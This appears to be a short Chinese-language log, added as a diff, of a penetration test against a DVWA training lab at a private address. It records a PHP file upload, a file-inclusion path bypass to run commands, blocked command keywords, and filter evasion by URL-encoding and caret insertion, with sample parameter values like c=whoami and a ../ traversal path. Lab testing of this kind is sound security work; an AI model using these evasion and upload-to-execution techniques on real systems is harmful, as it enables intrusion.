@@ -1,0 +1,19 @@
+# DVWA 上传 + 文件包含 联合测试 — 2026-12-12T00:40:39-05:00
+# target: http://192.168.123.172/dvwa/  (security=low)
+
+### 1) 双 uploaded 字段上传（先 benign 后 PHP）
+HTTP 200 succesfully uploaded
+
+### 2) FI 路径绕过 + 命令执行（who%61mi）
+HTTP 200 himobrine\lenovo
+
+### 3) 命令关键字被拦（对照）
+c=whoami     HTTP 403 blocked=1
+c=dir        HTTP 403 blocked=1
+c=hostname   HTTP 403 blocked=1
+
+### 4) caret 绕过
+HTTP 200 himobrine\lenovo
+
+### 5) 普通 ../ 被拦（对照）
+page=../../hackable/uploads/chainE.jpg  HTTP 403 Request blocked
